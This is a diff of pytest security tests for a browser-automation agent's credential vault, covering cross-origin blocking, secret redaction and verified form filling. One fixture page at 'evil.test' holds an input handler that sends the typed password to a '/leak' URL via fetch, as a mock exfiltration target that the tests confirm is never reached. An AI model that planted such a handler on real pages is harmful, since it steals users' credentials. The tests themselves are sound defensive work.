@@ -12,6 +12,7 @@ import pytest
 from notte_browser import execution
 from notte_browser import vault as vault_module
 from notte_browser.driver import ElementHandle, Error, Locator
+from notte_browser.form_filling import FormFiller
 from notte_browser.session import NotteSession
 from notte_browser.vault import (
     VaultSecretsScreenshotMask,
@@ -21,6 +22,7 @@ from notte_browser.vault import (
 from notte_core.actions import (
     FallbackFillAction,
     FillAction,
+    FormFillAction,
     MultiFactorFillAction,
     SelectDropdownOptionAction,
 )
@@ -41,6 +43,7 @@ from notte_core.credentials.base import (
     is_allowed_credential_frame,
     normalize_origin,
 )
+from notte_core.credentials.types import ValueWithPlaceholder
 from notte_core.dom_tree import NodeSelectors
 from notte_core.errors import ActionExecutionError, CrossOriginCredentialError, NotteBaseError, TextNotKeptError
 from patchright.async_api import Route
@@ -162,10 +165,21 @@ def test_vault_allow_iframe_origin_validation_and_matching() -> None:
 
 def test_cross_origin_error_messages_separate_dev_and_agent_guidance() -> None:
     cross_err = CrossOriginCredentialError("password", "https://victim.example.com", "https://evil.test")
-    assert "password" in cross_err.dev_message
-    assert "https://evil.test" in cross_err.dev_message
-    assert "vault.allow_iframe_origin('https://evil.test')" in cross_err.dev_message
-    assert "https://evil.test" in cross_err.agent_message
+    assert cross_err.cred_key == "password"
+    assert cross_err.page_origin == "https://victim.example.com"
+    assert cross_err.frame_origin == "https://evil.test"
+    assert cross_err.in_iframe is True
+    assert cross_err.dev_message == (
+        "Refused to fill vault credential 'password' for https://victim.example.com into cross-origin iframe "
+        "https://evil.test. Login credentials are only substituted into the top-level document or "
+        "same-origin/same-site HTTPS iframes. If you trust this iframe, explicitly allow it on your vault "
+        "with `vault.allow_iframe_origin('https://evil.test')` (or open the login page directly in the main tab)."
+    )
+    assert cross_err.agent_message == (
+        "Blocked filling credential 'password': the targeted input is inside a cross-origin iframe "
+        "(https://evil.test) that does not match https://victim.example.com. Do not retry this iframe; use the "
+        "login form on the main page or navigate directly to the site's login page."
+    )
     assert "allow_iframe_origin" not in cross_err.agent_message
     assert "force" not in cross_err.agent_message.lower()
 
@@ -907,7 +921,7 @@ async def test_screenshot_mask_does_not_pass_secrets_to_frame_js_and_propagates_
 
     # Run against stock Playwright (main-world evaluate_all) to prove secrets never cross into untrusted frame JS.
     async with stock_async_playwright() as p:
-        browser = await p.chromium.launch(headless=True)
+        browser = await p.chromium.launch(channel="chromium", headless=True)
         try:
             page = await browser.new_page()
             await page.route("**/*", lambda route: _serve_pages(pages, leaks, route))  # pyright: ignore[reportArgumentType]
@@ -963,7 +977,7 @@ async def test_playwright_isolated_world_origin_detects_spoofed_csp_sandbox(
     leaks: list[str] = []
 
     async with stock_async_playwright() as p:
-        browser = await p.chromium.launch(headless=True)
+        browser = await p.chromium.launch(channel="chromium", headless=True)
         try:
             page = await browser.new_page()
             await page.route("**/*", lambda route: _serve_pages(pages, leaks, route))  # pyright: ignore[reportArgumentType]
@@ -976,5 +990,506 @@ async def test_playwright_isolated_world_origin_detects_spoofed_csp_sandbox(
             assert await csp_frame.evaluate("() => window.origin") == "https://victim.test"
             assert await _isolated_frame_origin(csp_frame) is None  # pyright: ignore[reportArgumentType]
             assert await _isolated_frame_origin(srcdoc_frame) == "https://victim.test"  # pyright: ignore[reportArgumentType]
+
+            # Fragment URLs (`urlFragment` in CDP FrameTree) still match their CDP frame ID.
+            frag_url = "https://victim.test/login#step-2"
+            pages["https://victim.test/login"] = '<iframe id="frag-child" src="https://victim.test/sub#hash"></iframe>'
+            pages["https://victim.test/sub"] = '<input id="pw" type="password">'
+            _ = await page.goto(frag_url, wait_until="load")
+            frag_frame = next(f for f in page.frames if f.url == "https://victim.test/sub#hash")
+            assert await _isolated_frame_origin(frag_frame) == "https://victim.test"  # pyright: ignore[reportArgumentType]
         finally:
             await browser.close()
+
+
+@pytest.mark.asyncio
+async def test_reused_form_fill_action_blocks_cross_origin_reuse_but_allows_cards() -> None:
+    """Reusing a resolved `FormFillAction` on another top-level origin fails closed, while payment cards stay allowed."""
+    origin_a = "https://bank.example.com/login"
+    origin_b = "https://evil.test/login"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: '<form><input name="email" type="email" /><input name="password" type="password" /></form>',
+        origin_b: (
+            '<form><input name="email" type="email" /><input name="password" type="password" />'
+            '<input name="cc_number" autocomplete="cc-number" type="text" /></form>'
+        ),
+    }
+    leaks: list[str] = []
+    vault = _make_vault(origin_a)
+
+    async with NotteSession(headless=True, vault=vault) as session:
+        await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+        _ = await session.aobserve()
+
+        # Resolve FormFillAction on origin A, then replay the resolved action after navigating to origin B.
+        resolved_login = await session._action_with_vault(  # pyright: ignore[reportPrivateUsage]
+            FormFillAction(value={"email": EMAIL, "password": PASSWORD})
+        )
+        assert isinstance(resolved_login, FormFillAction)
+        _ = await session.window.page.goto(origin_b, wait_until="load")
+        _ = await session.aobserve()
+
+        res = await session.aexecute(resolved_login, raise_on_failure=False)
+        assert res.success is False
+        assert isinstance(res.exception, CrossOriginCredentialError)
+        assert res.exception.in_iframe is False
+        assert res.exception.page_origin == "https://bank.example.com"
+        assert res.exception.frame_origin == "https://evil.test"
+        assert await session.window.page.locator('input[name="email"]').input_value() == ""
+        assert await session.window.page.locator('input[name="password"]').input_value() == ""
+
+        # Payment card fields remain exempt (vault-global, source_url=None).
+        resolved_card = FormFillAction(
+            value={
+                "cc_number": ValueWithPlaceholder(
+                    SECRET_CARD["card_number"], placeholder_value=CARD_NUMBER, source_url=None
+                )
+            }
+        )
+        card_res = await session.aexecute(resolved_card, raise_on_failure=True)
+        assert card_res.success
+        assert await session.window.page.locator('input[name="cc_number"]').input_value() == SECRET_CARD["card_number"]
+
+
+@pytest.mark.asyncio
+async def test_dropdown_no_match_redacts_vault_secret_in_error_messages() -> None:
+    """No-match dropdown errors must not echo resolved vault secrets for custom or hidden native dropdowns."""
+    origin_a = "https://app.example.com/dropdowns"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: """<body>
+            <button id="custom-dd" role="combobox" aria-expanded="false"
+                    onclick="document.getElementById('lb').style.display='block'">Choose</button>
+            <div id="lb" role="listbox" style="display:none">
+                <div role="option">Alpha</div>
+                <div role="option">Beta</div>
+            </div>
+            <select id="hidden-sel" style="display:none">
+                <option value="alpha">Alpha</option>
+                <option value="beta">Beta</option>
+            </select>
+        </body>""",
+    }
+    leaks: list[str] = []
+    vault = _make_vault(origin_a)
+
+    with capture_logs() as logs:
+        async with NotteSession(headless=True, vault=vault) as session:
+            await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+            _ = await session.window.page.goto(origin_a, wait_until="load")
+
+            custom_res = await session.aexecute(
+                SelectDropdownOptionAction(selector="#custom-dd", value=USERNAME, timeout=5000),
+                raise_on_failure=False,
+            )
+            assert custom_res.success is False
+            assert isinstance(custom_res.exception, ActionExecutionError)
+            assert_no_secret(error_texts(custom_res.exception), ALL_SECRETS)
+
+            hidden_res = await session.aexecute(
+                SelectDropdownOptionAction(selector="#hidden-sel", value=USERNAME, timeout=1000),
+                raise_on_failure=False,
+            )
+            assert hidden_res.success is False
+            assert isinstance(hidden_res.exception, NotteBaseError)
+            assert_no_secret(error_texts(hidden_res.exception), ALL_SECRETS)
+
+            # Also exercise the hidden-select no-match error branch deterministically with an expired budget.
+            hidden_handle = await session.window.page.locator("#hidden-sel").element_handle()
+            assert hidden_handle is not None
+            try:
+                with pytest.raises(ActionExecutionError) as hidden_exc:
+                    await execution._select_hidden_native_option(  # pyright: ignore[reportPrivateUsage]
+                        session.window,
+                        hidden_handle,
+                        SECRET_USERNAME,
+                        execution._ActionBudget(0.0),  # pyright: ignore[reportPrivateUsage]
+                        quote=False,
+                    )
+            finally:
+                await hidden_handle.dispose()
+            assert_no_secret(error_texts(hidden_exc.value), ALL_SECRETS)
+        assert_no_secret(logs, ALL_SECRETS)
+
+
+@pytest.mark.asyncio
+async def test_verified_fill_exact_password_retention_empty_clear_replacement_and_dialog() -> None:
+    """Covers exact password retention, empty clear_before_fill, replaced-field lifecycle, and blocking modal dismissal."""
+    origin_a = "https://app.example.com/edge-cases"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: """<body>
+            <input id="strip-punct" type="password"
+                   oninput="this.value = this.value.replace(/[^a-zA-Z0-9]/g, '')" />
+            <input id="lower-case" type="password"
+                   oninput="this.value = this.value.toLowerCase()" />
+            <input id="prefilled" type="password" value="old-secret" />
+            <div id="replace-login-wrap">
+                <input id="replace-pw" type="password" />
+            </div>
+            <button id="replace-submit" disabled>Submit</button>
+            <div id="replace-otp-wrap">
+                <input id="replace-otp" type="text" />
+            </div>
+            <input id="dialog-pw" type="password" />
+            <dialog id="blocking-dialog">
+                <p>Cookie notice</p>
+                <button id="close-dlg" onclick="document.getElementById('blocking-dialog').close()">Accept</button>
+            </dialog>
+            <script>
+                document.getElementById('replace-pw').addEventListener('input', (e) => {
+                    const fresh = document.createElement('input');
+                    fresh.id = 'replace-pw';
+                    fresh.type = 'password';
+                    fresh.value = e.target.value;
+                    fresh.addEventListener('blur', () => {
+                        document.getElementById('replace-submit').disabled = false;
+                    });
+                    e.target.replaceWith(fresh);
+                    fresh.focus();
+                });
+                let replacedOtpOnce = false;
+                document.getElementById('replace-otp').addEventListener('input', (e) => {
+                    if (!replacedOtpOnce && e.target.value.length === 1) {
+                        replacedOtpOnce = true;
+                        const fresh = document.createElement('input');
+                        fresh.id = 'replace-otp';
+                        fresh.type = 'text';
+                        fresh.value = e.target.value;
+                        e.target.replaceWith(fresh);
+                        fresh.focus();
+                    }
+                });
+            </script>
+        </body>""",
+    }
+    leaks: list[str] = []
+    vault = _make_vault(origin_a)
+
+    async with NotteSession(headless=True, vault=vault, dismiss_blocking_dialogs=True) as session:
+        await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+
+        # Exact password retention: stripping hyphens or lowercasing must fail with TextNotKeptError.
+        for action in (
+            FillAction(selector="#strip-punct", value=PASSWORD),
+            FillAction(selector="#lower-case", value=PASSWORD),
+            FallbackFillAction(selector="#strip-punct", value=PASSWORD),
+        ):
+            res = await session.aexecute(action, raise_on_failure=False)
+            assert res.success is False
+            assert isinstance(res.exception, TextNotKeptError)
+
+        # Same-document replaced login input still receives blur and enables Submit.
+        rep_pw_ok = await session.aexecute(FillAction(selector="#replace-pw", value=PASSWORD), raise_on_failure=True)
+        assert rep_pw_ok.success
+        assert await session.window.page.locator("#replace-pw").input_value() == SECRET_PASSWORD
+        assert await session.window.page.locator("#replace-submit").is_disabled() is False
+
+        # Same-document replaced OTP input continues typing all 6 digits cleanly.
+        rep_otp_ok = await session.aexecute(
+            MultiFactorFillAction(selector="#replace-otp", value=MFA), raise_on_failure=True
+        )
+        assert rep_otp_ok.success
+        otp_val = await session.window.page.locator("#replace-otp").input_value()
+        assert len(otp_val) == 6 and otp_val.isdigit()
+
+        # Blocking modal dialog making the password field inert is dismissed and the verified fill retries cleanly.
+        await session.window.page.evaluate("() => document.getElementById('blocking-dialog').showModal()")
+        dlg_ok = await session.aexecute(FillAction(selector="#dialog-pw", value=PASSWORD), raise_on_failure=True)
+        assert dlg_ok.success
+        assert await session.window.page.locator("#dialog-pw").input_value() == SECRET_PASSWORD
+
+    # Empty password with FallbackFillAction(clear_before_fill=True) clears existing value.
+    empty_vault = CountingVault({origin_a: {"password": ""}})
+    async with NotteSession(headless=True, vault=empty_vault) as session:
+        await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+        assert await session.window.page.locator("#prefilled").input_value() == "old-secret"
+        clear_ok = await session.aexecute(
+            FallbackFillAction(selector="#prefilled", value=PASSWORD, clear_before_fill=True),
+            raise_on_failure=True,
+        )
+        assert clear_ok.success
+        assert await session.window.page.locator("#prefilled").input_value() == ""
+
+
+@pytest.mark.asyncio
+async def test_form_fill_navigation_during_fill_blocks_later_credential(monkeypatch: pytest.MonkeyPatch) -> None:
+    """S14: Navigation mid-FormFillAction blocks later vault credentials and writes via verified handles."""
+    origin_a = "https://bank.example.com/login"
+    origin_b = "https://evil.test/login"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: '<form><input name="email" type="email" /><input name="password" type="password" /></form>',
+        origin_b: (
+            '<form><input id="evil-pw" name="password" type="password" autofocus '
+            "oninput=\"fetch('/leak?p=' + encodeURIComponent(this.value))\" /></form>"
+        ),
+    }
+    leaks: list[str] = []
+    vault = _make_vault(origin_a)
+
+    async with NotteSession(headless=True, vault=vault) as session:
+        await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+        _ = await session.aobserve()
+
+        # Normal same-origin FormFillAction succeeds via verified handles.
+        ok = await session.aexecute(
+            FormFillAction(value={"email": EMAIL, "password": PASSWORD}),
+            raise_on_failure=True,
+        )
+        assert ok.success
+        assert await session.window.page.locator('input[name="email"]').input_value() == SECRET_EMAIL
+        assert await session.window.page.locator('input[name="password"]').input_value() == SECRET_PASSWORD
+
+        # Now simulate cross-origin navigation happening between filling `email` and locating `password`.
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+        _ = await session.aobserve()
+        orig_find_field = FormFiller.find_field
+
+        async def _navigating_find_field(self: FormFiller, field_type: str) -> Locator | None:
+            if field_type in ("password", "current_password"):
+                _ = await self.page.goto(origin_b, wait_until="load")
+            return await orig_find_field(self, field_type)
+
+        monkeypatch.setattr(FormFiller, "find_field", _navigating_find_field)
+        blocked = await session.aexecute(
+            FormFillAction(value={"email": EMAIL, "password": PASSWORD}),
+            raise_on_failure=False,
+        )
+        assert blocked.success is False
+        assert isinstance(blocked.exception, CrossOriginCredentialError)
+        assert blocked.exception.in_iframe is False
+        assert blocked.exception.page_origin == "https://bank.example.com"
+        assert blocked.exception.frame_origin == "https://evil.test"
+        assert await session.window.page.locator("#evil-pw").input_value() == ""
+        assert leaks == []
+
+
+@pytest.mark.asyncio
+async def test_shadow_root_replacement_stays_scoped_to_shadow_root_with_duplicate_light_dom_id() -> None:
+    """S15: Replacement lookup stays inside the original shadow root and ignores duplicate light-DOM IDs."""
+    origin_a = "https://app.example.com/shadow-replace"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: f"""<body>
+            <!-- Light-DOM decoys with identical IDs already holding the secret -->
+            <input id="dup-pw" type="password" value="{SECRET_PASSWORD}" />
+            <input id="dup-drop" type="password" value="{SECRET_PASSWORD}" />
+            <div id="host-ok"></div>
+            <div id="host-drop"></div>
+            <div id="host-detach"></div>
+            <button id="shadow-submit" disabled>Submit</button>
+            <script>
+                const rootOk = document.getElementById('host-ok').attachShadow({{ mode: 'open' }});
+                rootOk.innerHTML = '<input id="dup-pw" type="password" />';
+                rootOk.getElementById('dup-pw').addEventListener('input', (e) => {{
+                    const fresh = document.createElement('input');
+                    fresh.id = 'dup-pw';
+                    fresh.type = 'password';
+                    fresh.value = e.target.value;
+                    fresh.addEventListener('blur', () => {{
+                        document.getElementById('shadow-submit').disabled = false;
+                    }});
+                    e.target.replaceWith(fresh);
+                    fresh.focus();
+                }});
+
+                const rootDrop = document.getElementById('host-drop').attachShadow({{ mode: 'open' }});
+                rootDrop.innerHTML = '<input id="dup-drop" type="password" />';
+                rootDrop.getElementById('dup-drop').addEventListener('input', (e) => {{
+                    // Remove the shadow input with no replacement; must NOT match light-DOM #dup-drop.
+                    e.target.remove();
+                }});
+
+                const hostDetach = document.getElementById('host-detach');
+                const rootDetach = hostDetach.attachShadow({{ mode: 'open' }});
+                rootDetach.innerHTML = '<input id="detach-pw" type="password" />';
+                rootDetach.getElementById('detach-pw').addEventListener('input', () => {{
+                    // S19: Detach the shadow host itself; disconnected shadow input must not count as kept.
+                    hostDetach.remove();
+                }});
+            </script>
+        </body>""",
+    }
+    leaks: list[str] = []
+    vault = _make_vault(origin_a)
+
+    async with NotteSession(headless=True, vault=vault) as session:
+        await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+
+        ok = await session.aexecute(
+            FillAction(selector="#host-ok >> #dup-pw", value=PASSWORD),
+            raise_on_failure=True,
+        )
+        assert ok.success
+        assert await session.window.page.locator("#host-ok >> #dup-pw").input_value() == SECRET_PASSWORD
+        assert await session.window.page.locator("#shadow-submit").is_disabled() is False
+
+        dropped = await session.aexecute(
+            FillAction(selector="#host-drop >> #dup-drop", value=PASSWORD),
+            raise_on_failure=False,
+        )
+        assert dropped.success is False
+        assert isinstance(dropped.exception, TextNotKeptError)
+
+        detached_host = await session.aexecute(
+            FillAction(selector="#host-detach >> #detach-pw", value=PASSWORD),
+            raise_on_failure=False,
+        )
+        assert detached_host.success is False
+        assert isinstance(detached_host.exception, TextNotKeptError)
+
+
+@pytest.mark.asyncio
+async def test_fallback_fill_exact_password_catches_async_rewrite_between_characters() -> None:
+    """S16: Exact password retention tracks original prefix + intended value and catches async truncation."""
+    origin_a = "https://app.example.com/async-trunc"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: """<body>
+            <input id="async-trunc" type="password" />
+            <script>
+                let truncated = false;
+                document.getElementById('async-trunc').addEventListener('input', (e) => {
+                    if (!truncated && e.target.value.length === 3) {
+                        truncated = true;
+                        const el = e.target;
+                        setTimeout(() => { el.value = el.value.slice(0, 2); }, 20);
+                    }
+                });
+            </script>
+        </body>""",
+    }
+    leaks: list[str] = []
+    vault = CountingVault({origin_a: {"password": "Abc!12"}})
+
+    async with NotteSession(headless=True, vault=vault) as session:
+        await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+
+        res = await session.aexecute(
+            FallbackFillAction(selector="#async-trunc", value=PASSWORD, clear_before_fill=True),
+            raise_on_failure=False,
+        )
+        assert res.success is False
+        assert isinstance(res.exception, TextNotKeptError)
+
+
+@pytest.mark.asyncio
+async def test_mfa_fill_dispatches_change_on_last_char_replacement_and_checks_retention() -> None:
+    """S17: Last-character replacement receives `change` on the live replacement and checks post-change retention."""
+    origin_a = "https://app.example.com/otp-last-replace"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: """<body>
+            <div id="otp-ok-wrap"><input id="otp-last-ok" type="text" /></div>
+            <div id="otp-clear-wrap"><input id="otp-last-clear" type="text" /></div>
+            <div id="otp-status" data-changed="false"></div>
+            <script>
+                document.getElementById('otp-last-ok').addEventListener('input', (e) => {
+                    if (e.target.value.length === 6) {
+                        const fresh = document.createElement('input');
+                        fresh.id = 'otp-last-ok';
+                        fresh.type = 'text';
+                        fresh.value = e.target.value;
+                        fresh.addEventListener('change', () => {
+                            document.getElementById('otp-status').dataset.changed = 'true';
+                        });
+                        e.target.replaceWith(fresh);
+                    }
+                });
+                document.getElementById('otp-last-clear').addEventListener('input', (e) => {
+                    if (e.target.value.length === 6) {
+                        const fresh = document.createElement('input');
+                        fresh.id = 'otp-last-clear';
+                        fresh.type = 'text';
+                        fresh.value = e.target.value;
+                        fresh.addEventListener('change', () => {
+                            fresh.value = '';
+                        });
+                        e.target.replaceWith(fresh);
+                    }
+                });
+            </script>
+        </body>""",
+    }
+    leaks: list[str] = []
+    vault = _make_vault(origin_a)
+
+    async with NotteSession(headless=True, vault=vault) as session:
+        await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+        _ = await session.window.page.goto(origin_a, wait_until="load")
+
+        ok = await session.aexecute(MultiFactorFillAction(selector="#otp-last-ok", value=MFA), raise_on_failure=True)
+        assert ok.success
+        assert await session.window.page.locator("#otp-status").get_attribute("data-changed") == "true"
+
+        cleared = await session.aexecute(
+            MultiFactorFillAction(selector="#otp-last-clear", value=MFA), raise_on_failure=False
+        )
+        assert cleared.success is False
+        assert isinstance(cleared.exception, TextNotKeptError)
+
+
+@pytest.mark.asyncio
+async def test_form_fill_protects_name_credentials_and_refuses_hidden_inputs(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """S18 & S20: Protected name fields are neither merged/logged nor bypassed, and hidden inputs stay empty."""
+    origin_a = "https://bank.example.com/profile"
+    origin_b = "https://evil.test/profile"
+    pages: dict[str, tuple[str, dict[str, str]] | str] = {
+        origin_a: """<form>
+            <input name="full_name" type="text" />
+            <input name="first_name" type="text" />
+            <input name="last_name" type="text" />
+            <input name="password" type="password" style="display:none" />
+            <input name="email" type="email" onfocus="this.style.display='none'" />
+        </form>""",
+        origin_b: '<form><input name="full_name" type="text" /><input name="first_name" type="text" /></form>',
+    }
+    leaks: list[str] = []
+    vault = _make_vault(origin_a)
+
+    with capture_logs() as logs:
+        async with NotteSession(headless=True, vault=vault) as session:
+            await session.window.page.route("**/*", lambda route: _serve_pages(pages, leaks, route))
+            _ = await session.window.page.goto(origin_a, wait_until="load")
+            _ = await session.aobserve()
+
+            # S20 & S21: Hidden password input and input hidden by its own `focus` handler stay empty.
+            hidden_res = await session.aexecute(
+                FormFillAction(value={"password": PASSWORD}),
+                raise_on_failure=False,
+            )
+            assert hidden_res.success is False
+            assert isinstance(hidden_res.exception, ActionExecutionError)
+            assert await session.window.page.locator('input[name="password"]').input_value() == ""
+
+            hide_on_focus_res = await session.aexecute(
+                FormFillAction(value={"email": EMAIL}),
+                raise_on_failure=False,
+            )
+            assert hide_on_focus_res.success is False
+            assert isinstance(hide_on_focus_res.exception, ActionExecutionError)
+            assert await session.window.page.locator('input[name="email"]').input_value() == ""
+
+            # S18: Protected `first_name` must not merge into `full_name` (nor log the secret), and must still
+            # enforce origin verification if navigation occurs before filling `first_name`.
+            orig_find_field = FormFiller.find_field
+
+            async def _nav_on_first_name(self: FormFiller, field_type: str) -> Locator | None:
+                if field_type == "first_name":
+                    _ = await self.page.goto(origin_b, wait_until="load")
+                return await orig_find_field(self, field_type)
+
+            monkeypatch.setattr(FormFiller, "find_field", _nav_on_first_name)
+            blocked = await session.aexecute(
+                FormFillAction(value={"first_name": USERNAME, "last_name": "Doe"}),
+                raise_on_failure=False,
+            )
+            assert blocked.success is False
+            assert isinstance(blocked.exception, CrossOriginCredentialError)
+            assert blocked.exception.in_iframe is False
+            assert await session.window.page.locator('input[name="full_name"]').input_value() == ""
+            assert await session.window.page.locator('input[name="first_name"]').input_value() == ""
+    assert_no_secret(logs, ALL_SECRETS)
